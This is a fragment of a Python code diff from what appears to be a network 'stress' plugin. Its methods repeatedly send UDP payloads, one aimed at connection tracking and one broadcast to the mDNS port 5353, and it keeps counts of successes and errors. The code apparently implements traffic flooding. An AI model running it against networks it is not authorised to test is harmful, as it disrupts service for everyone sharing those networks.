+            sock.sendto(CONNTRACK_PAYLOAD, dest)
+            with self.stats_lock:
+                self.stats["ct"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _air_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_BROADCAST, 1)
+            sock.setblocking(False)
+            sock.sendto(AIRTIME_PAYLOAD, ("255.255.255.255", 5353))
+            with self.stats_lock:
+                self.stats["air"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def on_plugin_unload(self):
+        self._stop_stress()
+        with self.sockets_lock:
+            for sock in list(self.sockets):
+                self._safe_close_socket(sock)
+            self.sockets.clear()
